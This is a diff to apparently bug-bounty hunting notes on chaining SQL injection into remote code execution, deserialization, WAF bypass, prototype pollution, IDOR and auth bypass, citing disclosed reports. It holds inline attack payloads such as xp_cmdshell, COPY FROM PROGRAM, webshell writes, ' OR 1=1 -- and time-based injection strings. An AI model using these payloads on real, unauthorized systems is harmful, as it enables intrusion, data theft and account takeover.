-- **`hunt-rce`** — A SQLi against a DB user with `FILE`, `xp_cmdshell`, or `COPY FROM PROGRAM` privileges is an RCE primitive, not just a data-read. Chain primitive: MSSQL union-based SQLi → `EXEC xp_cmdshell 'whoami'` → RCE as `NT AUTHORITY\SYSTEM`; Postgres SQLi with `pg_read_server_files` or `COPY ... FROM PROGRAM 'id'` → RCE; MySQL SQLi with `FILE` → write webshell to web-root via `INTO OUTFILE`.
+- **`hunt-rce`** — A SQLi against a DB user with `FILE`, `xp_cmdshell`, or `COPY FROM PROGRAM` privileges is an RCE primitive, not just a data-read. Chain primitive: MSSQL union-based SQLi → `EXEC xp_cmdshell 'whoami'` → RCE as `NT AUTHORITY\SYSTEM`; Postgres SQLi with `pg_read_server_files` or `COPY ... FROM PROGRAM 'id'` → RCE; MySQL SQLi with `FILE` → write webshell to web-root via `INTO OUTFILE`. ERP/back-office stacks with stacked-query support + DBA credentials (QIWI contact-sys) convert SQLi into immediate RCE.
+- **`hunt-deserialization`** — A DB-write primitive (SQLi, config write) landing attacker-controlled objects in columns that later deserialize is full RCE: `EXPLAIN ANALYZE` + `ROLLBACK` transaction-escape → poisoned paper_trail row → YAML gadget RCE (#1663299); SQLi → `pickle` blob in a notifications column → `posix.system` (#361341). Hunt for stored-then-reified/rendered fields alongside SQLi.
+- **`hunt-ssrf`** — Origin-IP discovery is a WAF-bypass multiplier for SQLi: find the origin behind Cloudflare/edge via DNS history, certs, censys, then hit `origin/item/default{INJ}` directly (#1107536) or swap `Host:` headers to reach DB admin consoles (PgHero/Grafana, #687908).
+- **`hunt-prototype-pollution`** — TypeORM `OrmUtils.mergeDeep` prototype pollution → polluted `where` key injected into every subsequent query (`{"__proto__":{"where":{"name":"sqlinjection","where":null}}}`) turns object pollution into universal SQLi (#869574). Test deep-merge helpers on ORM save/find paths.
 - **`hunt-idor`** — Once SQLi gives you arbitrary read on the users table, you have the IDs/UUIDs needed to enumerate IDOR endpoints at scale. Chain primitive: blind SQLi extracts `users.uuid` column → feed UUIDs into `/api/users/{uuid}/profile` → confirmed mass IDOR-with-PII rather than a theoretical broken-access-control.
 - **`hunt-auth-bypass`** — Classic `' OR 1=1 --` in login forms or session tables is auth-bypass-via-SQLi. Chain primitive: SQLi on the `password_reset_tokens` table → read or insert a token row for `admin@target.com` → ATO without ever seeing the original password.
 - **`security-arsenal`** — Reach for the SQLi payload tree (WAF-bypass union variants `/**/UnIoN/**/SeLeCt/**/`, MSSQL `WAITFOR DELAY '0:0:10'`, MySQL `SLEEP(10)`, Postgres `pg_sleep(10)`, Oracle `DBMS_PIPE.RECEIVE_MESSAGE`, NoSQLi `{"$ne": null}` / `{"$where": "sleep(5000)"}`, second-order via stored-then-rendered fields).
